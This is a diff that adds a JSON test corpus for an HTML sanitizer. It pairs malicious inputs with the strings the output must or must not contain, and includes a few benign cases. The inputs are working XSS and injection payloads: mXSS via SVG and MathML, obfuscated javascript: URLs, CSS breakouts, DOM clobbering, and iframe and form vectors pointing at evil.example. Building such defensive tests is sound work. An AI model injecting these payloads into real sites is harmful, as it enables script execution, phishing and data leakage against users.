@@ -1,0 +1,149 @@
+{
+  "corpusVersion": "1.0.0",
+  "expectedPolicyVersion": "0.4.0-p3",
+  "maliciousVectors": [
+    {
+      "id": "mxss-svg-foreign-style",
+      "category": "mXSS",
+      "input": "<p>前文</p><svg><style><img src=x onerror=alert(1)></style></svg><p>后文</p>",
+      "mustNotContain": ["<svg", "<style", "onerror", "alert(1)"],
+      "mustContain": ["<p>前文</p>", "<p>后文</p>"]
+    },
+    {
+      "id": "mxss-mathml-table-desync",
+      "category": "mXSS",
+      "input": "<math><mtext><table><mglyph><style><!--</style><img title=\"--&gt;&lt;img src=1 onerror=alert(2)&gt;\"></table></mtext></math><p>safe</p>",
+      "mustNotContain": ["<math", "<mglyph", "onerror", "alert(2)"],
+      "mustContain": ["<p>safe</p>"]
+    },
+    {
+      "id": "rcdata-template-textarea-escape",
+      "category": "RCDATA",
+      "input": "<template><script>alert(3)</script><img src=x onerror=alert(3)></template><textarea><img src=x onerror=alert(4)></textarea><noscript><img src=x onerror=alert(5)></noscript><p>ok</p>",
+      "mustNotContain": ["<template", "<script", "<textarea", "<noscript", "onerror"],
+      "mustContain": ["<p>ok</p>"]
+    },
+    {
+      "id": "url-control-char-and-entity-obfuscation",
+      "category": "URL-Sink",
+      "input": "<p><a href=\"\u0001java\t\nscript:alert(1)\">click1</a><a href=\"&#106;&#97;vascript:alert(2)\">click2</a><a href=\"vb\u000bscript:msgbox(1)\">click3</a></p>",
+      "mustNotContain": ["javascript:", "vbscript:", "href="],
+      "mustContain": ["<a>click1</a>", "<a>click2</a>", "<a>click3</a>"]
+    },
+    {
+      "id": "url-backslash-open-redirect",
+      "category": "URL-Sink",
+      "input": "<p><a href=\"/\\evil.example/phish\">伪相对路径1</a><a href=\"\\\\evil.example/phish\">伪相对路径2</a><a href=\"///evil.example/phish\">三斜杠畸形路径</a></p>",
+      "mustNotContain": ["evil.example", "href="],
+      "mustContain": ["<a>伪相对路径1</a>", "<a>伪相对路径2</a>", "<a>三斜杠畸形路径</a>"]
+    },
+    {
+      "id": "static-sink-blob-and-svg-data-url",
+      "category": "Media-Sink",
+      "input": "<p><img src=\"blob:https://app.example.com/uuid-1\" alt=\"b\"><img src=\"data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+PC9zdmc+\" alt=\"s\"><video src=\"javascript:alert(1)\" poster=\"blob:https://app.example.com/p\"></video>保留文本</p>",
+      "mustNotContain": ["blob:", "image/svg+xml", "javascript:", "<img", "<video"],
+      "mustContain": ["<p>保留文本</p>"]
+    },
+    {
+      "id": "forged-katex-and-hljs-overlay",
+      "category": "Spoofing",
+      "input": "<p><span class=\"katex\"><span class=\"katex-html\" style=\"position:fixed;inset:0;z-index:99999\">FAKE LOGIN</span></span><code class=\"hljs\"><span class=\"hljs-keyword\" onmouseover=\"alert(1)\">const</span></code></p>",
+      "mustNotContain": ["katex", "FAKE LOGIN", "hljs", "onmouseover", "position"],
+      "mustContain": ["<code>const</code>"]
+    },
+    {
+      "id": "css-comment-desync-and-huge-dimension",
+      "category": "CSS-Injection",
+      "input": "<p style=\"constructor: /* ' */; position: fixed; top: 0; background-image: url(https://evil.example/t); font-size: 99999px; line-height: 999\">文本</p>",
+      "mustNotContain": ["position", "evil.example", "url(", "99999px", "constructor"],
+      "mustContain": ["<p>文本</p>"]
+    },
+    {
+      "id": "attr-multi-declaration-css-breakout",
+      "category": "CSS-Injection",
+      "input": "<p><mark data-color=\"#ff0; position: fixed; inset: 0\">高亮</mark></p><table><tbody><tr><td data-background-color=\"red; background: url(//evil.example)\" colwidth=\"120; width: 99999px\"><p>格</p></td></tr></tbody></table>",
+      "mustNotContain": [
+        "position",
+        "inset",
+        "evil.example",
+        "99999px",
+        "data-color=",
+        "data-background-color="
+      ],
+      "mustContain": ["<mark>高亮</mark>", "<p>格</p>"]
+    },
+    {
+      "id": "dom-clobbering-globals",
+      "category": "DOM-Clobbering",
+      "input": "<h1 id=\"location\" name=\"window\">标题</h1><p id=\"document\" name=\"__proto__\"><a id=\"top\" name=\"parent\" href=\"https://yaniv.dev/docs\">链接</a></p>",
+      "mustNotContain": ["id=\"location\"", "id=\"document\"", "id=\"top\"", "name="],
+      "mustContain": ["<h1>标题</h1>", "href=\"https://yaniv.dev/docs\""]
+    },
+    {
+      "id": "dangerous-media-and-form-attrs",
+      "category": "Attribute-Injection",
+      "input": "<iframe src=\"https://evil.example\" srcdoc=\"<script>alert(1)</script>\"></iframe><form action=\"https://evil.example\"><input type=\"password\" formaction=\"https://evil.example\"></form><ul><li><input type=\"checkbox\" checked><input type=\"text\" value=\"x\">任务</li></ul><img src=\"https://example.com/a.png\" srcset=\"https://evil.example/track 2x\">",
+      "mustNotContain": [
+        "<iframe",
+        "srcdoc",
+        "<form",
+        "type=\"password\"",
+        "type=\"text\"",
+        "formaction",
+        "srcset",
+        "evil.example"
+      ],
+      "mustContain": ["type=\"checkbox\"", "disabled", "src=\"https://example.com/a.png\""]
+    },
+    {
+      "id": "non-embed-div-url-and-image-leak",
+      "category": "Attribute-Injection",
+      "input": "<div url=\"javascript:alert(1)\" data-url=\"vbscript:msgbox(1)\" image=\"data:text/html,<script>alert(1)</script>\" data-image=\"data:image/svg+xml;base64,PHN2ZyBvbmxvYWQ9YWxlcnQoMSk+PC9zdmc+\" data-type=\"javascript:alert(2)\">普通容器</div><div class=\"embed-block\" url=\"javascript:alert(3)\" data-image=\"blob:https://app.example.com/uuid\">伪嵌入卡</div>",
+      "mustNotContain": [
+        "javascript:",
+        "vbscript:",
+        "data:text/html",
+        "image/svg+xml",
+        "blob:",
+        "url=\"",
+        "image=\""
+      ],
+      "mustContain": ["<div>普通容器</div>"]
+    },
+    {
+      "id": "table-col-span-billion-dos",
+      "category": "DoS-Bounds",
+      "input": "<table><colgroup><col span=\"100000000\" width=\"javascript:alert(1)\"></colgroup><tbody><tr><td>安全单元格</td></tr></tbody></table>",
+      "mustNotContain": ["100000000", "javascript:"],
+      "mustContain": ["<td>安全单元格</td>"]
+    }
+  ],
+  "benignVectors": [
+    {
+      "id": "legitimate-rich-typography",
+      "input": "<p style=\"text-align: center; line-height: 1.8\"><span style=\"color: #2563eb; font-size: 18px\"><strong>蓝色加粗</strong></span> 与 <mark data-color=\"#fef08a\">柔和黄底</mark></p>",
+      "mustContain": [
+        "text-align: center",
+        "line-height: 1.8",
+        "color: #2563eb",
+        "font-size: 18px",
+        "data-color=\"#fef08a\""
+      ]
+    },
+    {
+      "id": "legitimate-relative-and-mailto-links",
+      "input": "<p><a href=\"/docs/getting-started\">站内文档</a> · <a href=\"#overview\">页内章节</a> · <a href=\"mailto:security@example.com\">安全邮箱</a> · <a href=\"tel:+18005550199\">客服热线</a></p>",
+      "mustContain": [
+        "href=\"/docs/getting-started\"",
+        "href=\"#overview\"",
+        "href=\"mailto:security@example.com\"",
+        "href=\"tel:+18005550199\""
+      ]
+    },
+    {
+      "id": "legitimate-raster-data-image",
+      "input": "<p><img src=\"data:image/png;base64,iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAYAAAAfFcSJAAAADUlEQVR4nGNg+M+AAAADAQEAmeOZTQAAAABJRU5ErkJggg==\" alt=\"raster-ok\"></p>",
+      "mustContain": ["<img src=\"data:image/png;base64,", "alt=\"raster-ok\"", "loading=\"lazy\""]
+    }
+  ]
+}
